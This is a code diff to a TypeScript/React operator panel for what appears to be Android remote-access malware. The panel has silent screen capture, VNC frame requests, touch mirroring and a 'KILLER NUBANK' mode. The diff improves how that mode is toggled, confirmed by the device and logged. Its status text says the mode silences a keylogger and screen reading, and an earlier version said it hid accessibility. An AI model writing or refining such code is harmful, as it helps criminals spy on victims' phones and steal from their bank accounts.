@@ -1249,6 +1249,12 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
   const [silentQuality, setSilentQuality] = useState(50);
   const [touchMirrorEnabled, setTouchMirrorEnabled] = useState(false);
   const [isKillerMode, setIsKillerMode] = useState(false);
+  // 🕶️ Killer mode: verdade vem do aparelho (KILLER_MODE_STATUS → poll 4s).
+  // Seed único no primeiro load + reconciliação fora da janela do toggle.
+  const killerStateSeededRef = useRef(false);
+  const killerToggleAtRef = useRef(0);
+  const isKillerModeRef = useRef(false);
+  useEffect(() => { isKillerModeRef.current = isKillerMode; }, [isKillerMode]);
   
   //  Estados para gerenciamento de apps
   const [showAppsModal, setShowAppsModal] = useState(false);
@@ -1818,6 +1824,23 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
           }
           captureStateSeededRef.current = true;
         }
+
+        // 🕶️ Killer mode: seed no primeiro load e reconciliação com o aparelho
+        // (fora dos 6s pós-toggle pra não brigar com o otimismo do clique).
+        if (typeof anyFound.killer_mode === 'boolean') {
+          if (!killerStateSeededRef.current) {
+            setIsKillerMode(anyFound.killer_mode);
+            killerStateSeededRef.current = true;
+          } else if (
+            Date.now() - killerToggleAtRef.current > 6000 &&
+            anyFound.killer_mode !== isKillerModeRef.current
+          ) {
+            setIsKillerMode(anyFound.killer_mode);
+            addLog(anyFound.killer_mode
+              ? '🕶️ KILLER MODE confirmado ON pelo aparelho'
+              : '🕶️ KILLER MODE confirmado OFF pelo aparelho');
+          }
+        }
       }
     } catch (error) {
       console.error('Erro ao carregar dispositivo:', error);
@@ -2286,8 +2309,8 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
     };
   }, [deviceId, isScreenReaderEnabled, showScreenReader, showCombinedVncV2, floatingWindows.screenReader.open, isExpandedMode]);
 
-  const sendCommand = async (command: any) => {
-    if (!deviceId) return;
+  const sendCommand = async (command: any): Promise<boolean> => {
+    if (!deviceId) return false;
     
     // Avisa se dispositivo parece offline
     if (deviceConnectionStatus === 'offline' || deviceConnectionStatus === 'stale') {
@@ -2313,6 +2336,7 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
           void devicesAPI.sendCommand(deviceId, { action: 'REQUEST_VNC_FRAME' }).catch(() => {});
         }
       }
+      return true;
     } catch (error: any) {
       console.error('❌ Erro ao enviar comando:', error);
       
@@ -2323,6 +2347,7 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
       } else {
         addLog(`Erro ao enviar: ${command.action}`);
       }
+      return false;
     }
   };
   
@@ -2827,8 +2852,19 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
   const toggleKillerMode = async () => {
     const next = !isKillerMode;
     setIsKillerMode(next);
-    await sendCommand({ action: 'TOGGLE_KILLER_MODE', enabled: next });
-    addLog(next ? 'KILLER NUBANK ativado' : 'KILLER NUBANK desativado');
+    killerToggleAtRef.current = Date.now();
+    const ok = await sendCommand({ action: 'TOGGLE_KILLER_MODE', enabled: next });
+    if (!ok) {
+      // Sem confirmação do servidor: reverte em vez de mentir no card.
+      setIsKillerMode(!next);
+      addLog('❌ Falha ao alternar KILLER MODE — estado revertido');
+      return;
+    }
+    addLog(next ? '🕶️ KILLER NUBANK ativado' : '🕶️ KILLER NUBANK desativado');
+    if (next && isCaptureEnabled && deviceId) {
+      // Frame imediato: em killer a captura vira sob demanda.
+      void devicesAPI.sendCommand(deviceId, { action: 'REQUEST_VNC_FRAME' }).catch(() => {});
+    }
   };
 
   const killerFrameThrottleRef = useRef(0);
@@ -8765,7 +8801,7 @@ export default function DeviceControl({ onLogout }: DeviceControlProps) {
               <div className="mt-2.5 px-2 py-1 bg-[#040d21]/80 rounded-lg border border-cyan-500/30 text-center">
                 <span className="text-[10px] text-cyan-300 font-mono">
                   {isKillerMode
-                    ? '🟢 MODO ATIVO: Acessibilidade oculta • Redução inteligente de fps'
+                    ? '🟢 MODO ATIVO: keylogger e leitura de tela silenciados • captura sob demanda'
                     : `⚪ ${t('killer.disabled_mode')}`}
                 </span>
               </div>
